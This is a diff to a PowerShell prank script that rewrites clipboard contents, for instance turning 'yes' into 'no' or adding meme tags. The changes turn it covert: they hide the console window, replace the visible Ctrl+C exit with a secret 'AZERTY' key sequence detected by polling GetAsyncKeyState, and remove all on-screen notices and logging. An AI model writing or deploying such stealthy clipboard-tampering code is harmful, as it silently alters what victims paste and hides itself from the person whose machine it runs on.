@@ -1,5 +1,30 @@
 $ErrorActionPreference = 'SilentlyContinue'
 Add-Type -AssemblyName System.Windows.Forms
+
+if (-not ([System.Management.Automation.PSTypeName]'ClipAPI').Type) {
+    Add-Type @"
+using System;
+using System.Runtime.InteropServices;
+public static class ClipAPI {
+    [DllImport("user32.dll")] public static extern short GetAsyncKeyState(int vKey);
+    [DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();
+    [DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
+}
+"@
+}
+[ClipAPI]::ShowWindow([ClipAPI]::GetConsoleWindow(), 0) | Out-Null
+
+$_kb = ""
+function Test-Azerty {
+    foreach ($v in @(0x41,0x5A,0x45,0x52,0x54,0x59)) {
+        if ([ClipAPI]::GetAsyncKeyState($v) -band 1) {
+            $script:_kb = ($script:_kb + [char]$v)[-6..-1] -join ''
+            if ($script:_kb -eq 'AZERTY') { return $true }
+        }
+    }
+    return $false
+}
+
 $WORD_MAP = [ordered]@{
     'yes'        = 'no'
     'no'         = 'ABSOLUTELY YES, 100%'
@@ -62,14 +87,6 @@ function Apply-Substitutions {
     return $Text
 }
 
-Clear-Host
-Write-Host ""
-Write-Host "  CLIPBOARD HIJACK ACTIVATED" -ForegroundColor Magenta
-Write-Host "  Everything you copy is now property of the meme council." -ForegroundColor Yellow
-Write-Host "  Press Ctrl+C to free your clipboard." -ForegroundColor DarkGray
-Write-Host ""
-Start-Sleep -Milliseconds 1000
-
 $lastContent  = [System.Windows.Forms.Clipboard]::GetText()
 $originalSave = $lastContent
 $startTime    = [DateTime]::UtcNow
@@ -77,6 +94,7 @@ $hijackCount  = 0
 
 try {
     while ($true) {
+        if (Test-Azerty) { break }
         Start-Sleep -Milliseconds 400
 
         $current = [System.Windows.Forms.Clipboard]::GetText()
@@ -94,7 +112,6 @@ try {
         } else {
             $trolled = Apply-Substitutions -Text $current
             if ($trolled -eq $current) {
-                # No substitutions matched — still troll it with a tag
                 $tag     = @("(skibidi)", "(ratio)", "(L bozo)", "(no cap)", "(sus)") | Get-Random
                 $trolled = "$current $tag"
             }
@@ -103,15 +120,10 @@ try {
         [System.Windows.Forms.Clipboard]::SetText($trolled)
         $lastContent = $trolled
         $hijackCount++
-        Write-Host "  [Hijack #$hijackCount] '$($current.Substring(0, [Math]::Min(40,$current.Length)))...' -> trolled" -ForegroundColor DarkMagenta
     }
 }
 finally {
-    # Restore original clipboard content
     if (-not [string]::IsNullOrEmpty($originalSave)) {
         [System.Windows.Forms.Clipboard]::SetText($originalSave)
     }
-    Write-Host ""
-    Write-Host "  Clipboard freed! Total hijacks: $hijackCount" -ForegroundColor Green
-    Write-Host ""
 }
